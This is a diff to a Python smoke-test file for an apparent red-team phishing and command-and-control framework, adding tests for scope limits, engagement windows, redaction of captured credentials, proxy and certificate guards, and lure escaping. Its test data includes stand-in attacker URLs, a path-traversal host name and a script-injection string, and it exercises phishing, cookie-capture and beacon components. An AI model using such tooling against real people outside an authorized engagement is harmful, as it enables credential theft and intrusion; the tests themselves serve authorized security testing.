@@ -5,7 +5,6 @@ Run: python -m pytest tests/ -q   (or plain: python tests/test_smoke.py)
 """
 from __future__ import annotations
 
-import hashlib
 import json
 import os
 import re
@@ -22,7 +21,7 @@ from segf.db import Store
 from segf.scope import Scope
 from segf.recon.collect import people_from_csv, candidate_emails, infer_pattern
 from segf.recon.graph import rank, build_edges, attack_path
-from segf.net.dns import build_query, parse_response, encode_name, read_name, b32, unb32
+from segf.net.dns import build_query, read_name, b32, unb32
 from segf.net.dkim import DKIMSigner, generate_keypair
 from segf.pretext.engine import Library, preview, lint_text
 from segf.phish.landing import Landing, LandingConfig
@@ -31,7 +30,7 @@ from segf.net.smtp import SmtpConfig
 from segf.c2.protocol import psk_from, register_frame, open_register, seal, open_sealed
 from segf.c2.server import C2, add_task, show_sessions
 from segf.c2.beacon import Beacon
-from segf.lures.gen import build_hta, build_iso, build_pdf, build_bundle, stager_ps1
+from segf.lures.gen import build_iso, build_bundle, stager_ps1
 from segf.report.report import gather, render_html, render_json
 from segf.infra.provision import make_plan
 from segf.util import ScopeError
@@ -150,7 +149,7 @@ def main() -> int:
     landing.start()
     time.sleep(0.6)
     try:
-        st, body = http_get(f"http://127.0.0.1:18099/health")
+        st, body = http_get("http://127.0.0.1:18099/health")
         check("landing health", st == 200 and "ok" in body)
         st, body = http_get(f"http://127.0.0.1:18099/t/{tok}")
         check("tracking link redirects/renders", st in (200, 302), f"(status={st})")
@@ -188,7 +187,7 @@ def main() -> int:
         payload2 = b.beacon_once()
         check("beacon received task", any(t["id"] == tid for t in payload2.get("tasks", [])),
               f"({payload2.get('tasks')})")
-        payload3 = b.beacon_once()
+        b.beacon_once()
         tasks = store.tasks(b.session)
         check("task output returned", any(t["status"] == "done" and "host" in (t["output"] or "") for t in tasks),
               f"({show_sessions(store).splitlines()[0] if tasks else 'no tasks'})")
@@ -787,6 +786,213 @@ def main() -> int:
                                "verification_uri": "https://microsoft.com/devicelogin"})
     check("device pretext injects real user code", "ABCD-EFGH" in _d18.text
           and "microsoft.com/devicelogin" in _d18.text)
+
+    # 19. Production hardening (1.2.1): version sync, dispatch guards, error containment
+    import tomllib as _tomllib19
+    _root19 = Path(__file__).resolve().parent.parent
+    _pyproj19 = _tomllib19.loads((_root19 / "pyproject.toml").read_text(encoding="utf-8"))
+    import segf as _segf19
+    check("package version sync", _segf19.__version__ == _pyproj19["project"]["version"],
+          f"({_segf19.__version__} vs {_pyproj19['project']['version']})")
+
+    from segf.identity.postcapture import _execute_step as _exec_step19, run_playbook as _run_pb19
+    from segf.util import ScopeError as _ScopeErr19
+
+    class _StubGmail19:
+        def send_mail(self, **kw):
+            self.kw = kw
+            return {"sent": True}
+
+    _stub19 = _StubGmail19()
+    _exec_step19(_stub19, "send_mail", {"to": ["a@b.example"], "subject": "s",
+                                       "body_text": "hi", "body_html": "<p>hi</p>"})
+    check("gmail send dispatch drops html kwarg",
+          "body_html" not in _stub19.kw and _stub19.kw.get("body_text") == "hi")
+
+    _okta_row19 = dict(_dc_row)
+    _okta_row19["provider"] = "okta"
+    try:
+        _run_pb19(store, scope, _okta_row19, {"name": "t19", "steps": [{"name": "m", "action": "me"}]},
+                  authorization="SOW-2026-014", live=True)
+        check("okta token rejected by playbook runner", False)
+    except _ScopeErr19:
+        check("okta token rejected by playbook runner", True)
+
+    _expired19 = dict(_dc_row)
+    _expired19["expires_at"] = "2020-01-01T00:00:00+00:00"
+    _expired19["refresh_token"] = "rt-dead"
+    _expired19["access_token"] = "at-old"
+    _ref_fail19 = _run_pb19(store, scope, _expired19,
+                            {"name": "t19", "steps": [{"name": "m", "action": "me"}]},
+                            authorization="SOW-2026-014", live=True,
+                            endpoint_base="http://127.0.0.1:9")
+    check("refresh failure returns error summary", _ref_fail19.get("status") == "error"
+          and "refresh" in _ref_fail19.get("detail", ""))
+
+    from segf.identity.device import _poll_one as _poll_one19
+    _bogus19 = store.add_token_record(eid, "bogus", "device_pending", status="pending",
+                                      device_code="x", client_id="c")
+    _bogus_res19 = _poll_one19(store, store.token_record(_bogus19),
+                               client_secret="", timeout=5, endpoint_base="")
+    check("poll_one contains provider errors", _bogus_res19["status"] == "error")
+
+    _scope2_raw = json.loads((_root19 / "examples" / "scope.example.json").read_text(encoding="utf-8"))
+    _scope2_raw["engagement"] = "ACME2-RT-2026-014"
+    _scope2_path = tmp / "scope2.json"
+    _scope2_path.write_text(json.dumps(_scope2_raw), encoding="utf-8")
+    _scope2_19 = Scope.load(str(_scope2_path))
+    _eid2_19 = store.create_engagement(_scope2_19)
+    store.create_campaign(_eid2_19, "cb2", "it-mfa-reenroll")
+    _xflow19 = create_consent_flow(
+        store, eid, _prov, client_id="fake-client",
+        redirect_uri="http://127.0.0.1:18105/oauth/callback",
+        scopes=["openid"], campaign_id=int(_dc_camp["id"]),
+        person_id=int(_person2["person_id"]), target_token=_tok_b, endpoint_base=_fake_base)
+    _land2_19 = Landing(store, LandingConfig(campaign="cb2", engagement=_scope2_19.engagement,
+                                             host="127.0.0.1", port=18105, idp_base=_fake_base))
+    _land2_19.start(); time.sleep(0.4)
+    try:
+        _st19, _body19 = http_get(f"http://127.0.0.1:18105/oauth/callback?code=good-code&state={_xflow19['state']}")
+        _xrow19 = store.token_record(int(_xflow19["flow_id"]))
+        check("oauth callback rejects cross-engagement state",
+              "could not be completed" in _body19 and _xrow19["status"] == "pending")
+    finally:
+        _land2_19.server.stop()
+
+    # 20. Audit hardening (1.2.1 P1/P2): redaction, scope/window, egress, lures, certs
+    from segf.report.report import _redact_capture as _rc20
+    _r1_20 = _rc20("session_replay", {"ok": True, "status": 200,
+                                     "final_url": "https://idp.example/auth?code=SECRETSTATE",
+                                     "cookie_names": ["ESTSAUTH"]})
+    check("session_replay url query stripped", "SECRETSTATE" not in str(_r1_20)
+          and _r1_20["final_url"] == "https://idp.example/auth")
+    _r2_20 = _rc20("unknown_kind", {"nested": {"password": "hunter2",
+                                               "link": "https://x.example/y?token=abc123"},
+                                    "access_token": "tok-value-123"})
+    check("unknown capture kind scrubbed fail-closed",
+          "hunter2" not in str(_r2_20) and "abc123" not in str(_r2_20)
+          and "tok-value-123" not in str(_r2_20) and _r2_20["nested"]["password_length"] == 7)
+    _r3_20 = _rc20("device_code_issued", {"user_code": "ABCD-EFGH",
+                                          "verification_uri": "https://microsoft.com/devicelogin?user_code=ABCD-EFGH"})
+    check("device_code_issued strips code from uri", "ABCD-EFGH" not in str(_r3_20))
+
+    from segf.infra.age import check_domain_age as _cda20
+    _age20 = _cda20("login.freshage20.example", 14, fetcher=lambda d: {})
+    check("domain age fails closed on unknown", _age20["ok"] is False and _age20["age_days"] is None)
+    import segf.infra.age as _age_mod20
+    from segf.phish.sender import _check_infra_age as _check_age20
+    _orig_cda20 = _age_mod20.check_domain_age
+    _age_mod20.check_domain_age = lambda dom, min_days, fetcher=None: {  # type: ignore[assignment]
+        "domain": dom, "age_days": None, "min_age_days": min_days, "ok": False}
+    _saved_min20 = scope.min_infra_age_days
+    scope.min_infra_age_days = 14
+    try:
+        _check_age20(scope, ["login.example.com"])
+        check("sender age gate fails closed", False)
+    except Exception:
+        check("sender age gate fails closed", True)
+    finally:
+        scope.min_infra_age_days = _saved_min20
+        _age_mod20.check_domain_age = _orig_cda20
+
+    store.create_campaign(_eid2_19, "mfa-wave-1", "it-mfa-reenroll")
+    try:
+        Landing(store, LandingConfig(campaign="mfa-wave-1", host="127.0.0.1", port=18107))
+        check("ambiguous campaign name refused", False)
+    except SystemExit:
+        check("ambiguous campaign name refused", True)
+
+    _scope3_raw = json.loads((_root19 / "examples" / "scope.example.json").read_text(encoding="utf-8"))
+    _scope3_raw["engagement"] = "PAST-RT-2020-001"
+    _scope3_raw["window"] = {"start": "2020-01-01T00:00:00+00:00", "end": "2020-01-31T18:00:00+00:00"}
+    _scope3_path = tmp / "scope3.json"
+    _scope3_path.write_text(json.dumps(_scope3_raw), encoding="utf-8")
+    _eid3_20 = store.create_engagement(Scope.load(str(_scope3_path)))
+    _pid3_20 = store.upsert_person(_eid3_20, "past@acme.example", name="Past Vic")
+    _cid3_20 = store.create_campaign(_eid3_20, "past1", "it-mfa-reenroll")
+    _tok3_20 = store.add_target(_cid3_20, _pid3_20)
+    _past_land20 = Landing(store, LandingConfig(campaign="past1", engagement="PAST-RT-2020-001",
+                                                host="127.0.0.1", port=18106))
+    _past_land20.start(); time.sleep(0.4)
+    try:
+        _st20, _body20 = http_post(f"http://127.0.0.1:18106/login?t={_tok3_20}",
+                                   {"t": _tok3_20, "login": "past@acme.example", "password": "Whatever1!"})
+        _caps3_20 = store.captures(_cid3_20)
+        check("landing refuses capture outside window",
+              not any(c["kind"] == "credentials" for c in _caps3_20))
+    finally:
+        _past_land20.server.stop()
+
+    from segf.aitm.proxy import Proxy as _Proxy20, ProxyConfig as _PCfg20
+    try:
+        _Proxy20(_PCfg20(upstream="https://evil.example.org", public_base="http://127.0.0.1:18444",
+                         engagement=scope.engagement, behind_proxy=True), store)
+        check("proxy refuses out-of-scope upstream", False)
+    except ValueError:
+        check("proxy refuses out-of-scope upstream", True)
+    _px20 = _Proxy20(_PCfg20(upstream="http://127.0.0.1:18080", public_base="http://login.example.com",
+                             behind_proxy=True,
+                             host_map={"login.example.com": "http://127.0.0.1:18080"}), store)
+    check("proxy refuses unknown mapped host", _px20._ctx_for({"host": "unknown.example.com"}) is None)
+    _px20.jars["k1"] = {"session": "abc"}
+    _rep20 = _px20.replay("k1", url="https://evil.example.org/steal")
+    check("replay refuses non-upstream target", _rep20["ok"] is False
+          and "configured upstream" in _rep20["reason"])
+    _px20b = _Proxy20(_PCfg20(upstream="http://127.0.0.1:18080", public_base="http://127.0.0.1:18445",
+                              behind_proxy=True, egress_proxy="https://u:p@gate.example:8443"), store)
+    check("egress scheme preserved", _px20b._egress_parts()[0] == "https")
+
+    from segf.aitm.phishlets import Phishlet as _Phishlet20, load_phishlet as _load_pl20
+    _okta20 = _load_pl20("okta")
+    _sid20 = _okta20.extract(body=b"", set_cookie_text="a=1\nsid=xyz789; Path=/",
+                             cookie_text="", up_host="acme.okta.com")
+    check("phishlet extracts later set-cookie lines", _sid20.get("sid") == "xyz789")
+    try:
+        _Phishlet20.from_dict({"name": "x", "extractors": [{"name": "a", "source": "bogus", "pattern": "x"}]})
+        check("phishlet schema validation", False)
+    except ValueError:
+        check("phishlet schema validation", True)
+
+    from segf.aitm.proxy import ensure_cert as _ensure20
+    try:
+        _ensure20("../../evil.com", str(tmp / "certx"))
+        check("ensure_cert rejects traversal host", False)
+    except ValueError:
+        check("ensure_cert rejects traversal host", True)
+    _c20a, _k20a = _ensure20("login.example.com", str(tmp / "certx"))
+    Path(_c20a).write_text("garbage")
+    _c20b, _k20b = _ensure20("login.example.com", str(tmp / "certx"))
+    check("ensure_cert regenerates corrupt pair", Path(_c20b).read_bytes().startswith(b"-----BEGIN CERTIFICATE-----"))
+
+    from segf.c2.csbeacon import render_cs_beacon as _render_cs20
+    _cs20 = _render_cs20("https://cdn.example.com/__INTERVAL__", psk_from("render-test"))
+    check("cs render is single-pass", "__INTERVAL__" in _cs20 and "Interval = 60" in _cs20)
+    try:
+        _render_cs20("https://cdn.example.com", psk_from("render-test"), interval=float("nan"))
+        check("cs render rejects nan interval", False)
+    except ValueError:
+        check("cs render rejects nan interval", True)
+    _csq20 = _render_cs20('https://cdn.example.com/a"b', psk_from("render-test"))
+    check("cs render escapes quotes in url", '\\"' in _csq20)
+
+    from segf.lures.gen import build_bundle as _bundle20, build_clickfix as _bcf20
+    _cf20 = _bcf20(tmp / "cf20.html", "x</script><script>alert(1)</script>")
+    check("clickfix js string cannot break out", "</script><script>alert(1)" not in _cf20.read_text(encoding="utf-8"))
+    try:
+        _bundle20(tmp / "bundle20", stager_url="http://127.0.0.1:9/s.ps1", host="files.example",
+                  beacon_psk="")
+        check("bundle rejects empty beacon psk", False)
+    except ValueError:
+        check("bundle rejects empty beacon psk", True)
+
+    _px20c = _Proxy20(_PCfg20(upstream="https://login.acme.example", public_base="http://127.0.0.1:18446",
+                              behind_proxy=True, campaign="mfa-wave-1", engagement=scope.engagement), store)
+    _px20c._capture_set_cookies(_tok_a, [("Set-Cookie", "session=abc123; Path=/")], "/")
+    _px20c._capture_set_cookies(_tok_a, [("Set-Cookie", "session=; Max-Age=0")], "/")
+    _caps20 = [json.loads(c["data"] or "{}") for c in store.captures(int(_dc_camp["id"]))
+               if c["kind"] == "aitm_cookies" and c.get("token") == _tok_a]
+    check("cookie deletion tombstone persisted",
+          bool(_caps20) and _caps20[-1].get("jar_cleared") is True and _caps20[-1].get("cookies") == {})
 
     print()
     if FAILURES:
